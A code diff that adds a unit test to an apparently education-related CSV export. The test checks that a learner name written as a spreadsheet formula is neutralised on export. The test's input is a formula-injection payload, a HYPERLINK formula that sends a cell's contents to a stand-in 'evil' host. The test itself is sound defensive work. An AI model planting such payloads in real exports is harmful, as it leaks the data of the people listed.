@@ -190,6 +190,13 @@ describe("class analysis", () => {
     d.results[0].name = "Surname, First";
     expect(classAnalysisCsv(d)).toContain('"Surname, First"');
   });
+  it("does not let a learner name run as a spreadsheet formula", () => {
+    const d = analysisData(2);
+    d.results[0].name = '=HYPERLINK("http://evil/?"&A2,"Click")';
+    const csv = classAnalysisCsv(d);
+    expect(csv).not.toMatch(/(^|,)"?=HYPERLINK/m);
+    expect(csv).toContain("'=HYPERLINK");
+  });
   it("writes a sample analysis for a visual check when asked", () => {
     const out = process.env.EDUTRACK_PDF_OUT;
     if (!out) return;
